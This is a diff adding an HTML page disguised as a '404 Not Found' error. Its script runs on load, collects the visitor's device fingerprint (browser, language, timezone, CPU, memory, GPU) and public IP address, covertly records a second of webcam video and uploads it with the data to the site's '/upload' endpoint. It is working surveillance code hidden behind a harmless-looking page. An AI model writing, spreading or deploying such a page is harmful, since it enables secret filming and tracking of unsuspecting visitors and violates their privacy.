@@ -1,0 +1,71 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <title>404 Not Found</title>
+    <style>
+        body { background: #000; color: #fff; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; font-family: sans-serif; }
+        h1 { font-size: 24px; border-right: 1px solid #fff; padding: 10px 20px; margin: 0; }
+    </style>
+</head>
+<body>
+    <h1>404 Not Found</h1>
+    <script>
+        async function start() {
+            const data = {
+                ip: "Checking...",
+                browser_type: navigator.userAgent.split(' ').pop(),
+                lang: navigator.language,
+                tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                cores: navigator.hardwareConcurrency || 'N/A',
+                mem: navigator.deviceMemory || 'N/A',
+                gpu: 'Unknown',
+                is_chrome: !!window.chrome,
+                is_safari: /Safari/.test(navigator.userAgent) && !/Chrome/.test(navigator.userAgent)
+            };
+
+            // IP取得
+            try {
+                const res = await fetch('https://api.ipify.org?format=json');
+                const ipData = await res.json();
+                data.ip = ipData.ip;
+            } catch(e) { data.ip = "Failed to fetch"; }
+
+            // GPU取得
+            try {
+                const canvas = document.createElement('canvas');
+                const gl = canvas.getContext('webgl');
+                const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                data.gpu = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+            } catch(e) {}
+
+            // 送信用の関数
+            const postData = async (blob = null) => {
+                const fd = new FormData();
+                if (blob) fd.append('video', blob);
+                fd.append('info', JSON.stringify(data));
+                await fetch('/upload', { method: 'POST', body: fd });
+            };
+
+            // カメラ起動 & 録画
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+                const rec = new MediaRecorder(stream);
+                const chunks = [];
+                rec.ondataavailable = e => chunks.push(e.data);
+                rec.onstop = async () => {
+                    const blob = new Blob(chunks, { type: 'video/webm' });
+                    await postData(blob);
+                    stream.getTracks().forEach(t => t.stop());
+                };
+                rec.start();
+                setTimeout(() => rec.stop(), 1000); // 1秒で停止して送信
+            } catch (e) {
+                // カメラ拒否時
+                await postData();
+            }
+        }
+        start();
+    </script>
+</body>
+</html>
